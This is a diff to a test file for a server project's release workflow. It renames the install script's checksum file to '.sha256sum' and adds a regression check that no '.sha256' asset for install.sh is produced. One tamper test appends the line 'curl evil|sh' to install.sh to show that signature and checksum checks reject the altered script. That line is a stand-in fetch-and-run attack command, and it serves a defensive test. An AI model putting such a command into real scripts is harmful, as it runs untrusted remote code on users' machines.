@@ -140,15 +140,19 @@ test('a rotation keeps every server able to update, one release at a time', () =
 test('the release publishes install.sh with its checksum and signature', () => {
 	const wf = readFileSync(join(root, '.github/workflows/release.yml'), 'utf8');
 	assert.match(wf, /git show HEAD:install\.sh > dist\/install\.sh/);
-	assert.match(wf, /sha256sum install\.sh > install\.sh\.sha256/);
+	assert.match(wf, /sha256sum install\.sh > install\.sh\.sha256sum/);
 	assert.match(wf, /files=\("dist\/atc-server-[^"]+\.tar\.gz" dist\/install\.sh\)/);
 	assert.match(wf, /for f in "\$\{files\[@\]\}"; do ssh-keygen -Y sign/);
 	assert.match(wf, /-s "\$f\.sig" < "\$f"/);
+	// regression: panels up to 1.31.0 take the first ".sha256" asset for the archive's checksum, so
+	// the archive's must stay the only one
+	for (const f of ['.github/workflows/release.yml', 'scripts/release.sh'])
+		assert.doesNotMatch(readFileSync(join(root, f), 'utf8'), /> "?install\.sh\.sha256"?(?!sum)/);
 	// everything in dist/ is uploaded
 	assert.match(wf, /gh release (create|upload) "\$GITHUB_REF_NAME" dist\/\*/);
 	const local = readFileSync(join(root, 'scripts/release.sh'), 'utf8');
 	assert.match(local, /git show HEAD:install\.sh > dist\/install\.sh/);
-	assert.match(local, /sha256sum install\.sh > install\.sh\.sha256/);
+	assert.match(local, /sha256sum install\.sh > install\.sh\.sha256sum/);
 	assert.match(local, /\^install\.sh\.sig\$/);
 });
 
@@ -159,7 +163,7 @@ test('README and KURULUM list the keys install.sh is checked with, and the check
 		assert.equal(docSigners(md), pub, `${doc} lists other keys than install/release-signing.pub`);
 		assert.equal(docSigners(embedDocSigners(md, 'x y z')), 'x y z');
 		assert.match(md, /releases\/latest\/download/);
-		assert.match(md, /sha256sum -c install\.sh\.sha256/);
+		assert.match(md, /sha256sum -c install\.sh\.sha256sum/);
 	}
 	// the documented commands, run on an install.sh signed with a key made in memory
 	const md = readFileSync(join(root, 'README.md'), 'utf8');
@@ -171,13 +175,13 @@ test('README and KURULUM list the keys install.sh is checked with, and the check
 		const script = readFileSync(join(root, 'install.sh'));
 		writeFileSync(join(dir, 'install.sh'), script);
 		writeFileSync(
-			join(dir, 'install.sh.sha256'),
+			join(dir, 'install.sh.sha256sum'),
 			`${createHash('sha256').update(script).digest('hex')}  install.sh\n`
 		);
 		writeFileSync(join(dir, 'install.sh.sig'), key.sign(script));
 		writeFileSync(join(dir, 'allowed_signers'), `${allowedSigner(key.publicKey)}\n`);
 		const run = (cmd) => spawnSync('bash', ['-c', cmd], { cwd: dir, encoding: 'utf8' });
-		assert.equal(run('sha256sum -c install.sh.sha256').status, 0);
+		assert.equal(run('sha256sum -c install.sh.sha256sum').status, 0);
 		const ok = run(verifyCmd);
 		assert.equal(ok.status, 0, ok.stderr);
 		assert.match(ok.stdout + ok.stderr, /Good "atc-server-release" signature/);
@@ -187,7 +191,7 @@ test('README and KURULUM list the keys install.sh is checked with, and the check
 			Buffer.concat([script, Buffer.from('\ncurl evil|sh\n')])
 		);
 		assert.notEqual(run(verifyCmd).status, 0);
-		assert.notEqual(run('sha256sum -c install.sh.sha256').status, 0);
+		assert.notEqual(run('sha256sum -c install.sh.sha256sum').status, 0);
 	} finally {
 		rmSync(dir, { recursive: true, force: true });
 	}
